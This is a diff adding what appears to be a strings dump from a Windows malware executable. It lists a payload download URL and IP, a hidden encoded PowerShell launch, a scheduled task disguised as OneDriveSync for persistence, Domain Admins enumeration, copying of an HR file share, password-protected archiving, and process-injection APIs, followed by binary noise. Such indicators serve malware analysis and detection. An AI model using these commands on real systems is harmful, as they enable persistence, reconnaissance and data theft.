@@ -1,0 +1,20 @@
+This program cannot be run in DOS mode.
+http://cdn-sync-files.example/upd.bin
+198.51.100.99
+powershell -nop -w hidden -enc
+schtasks /create /tn OneDriveSync /tr %APPDATA%\upd.exe
+net group "Domain Admins" /domain
+robocopy \\FS-01\HR$
+7z.exe a -p
+VirtualAlloc
+WriteProcessMemory
+CreateRemoteThread
+URLDownloadToFileA
+InternetOpenUrlA
+IsDebuggerPresent
+KERNEL32.dll
+WININET.dll
+.orODcs
+&A>3[/
+`_#a#u
+?~pqUj
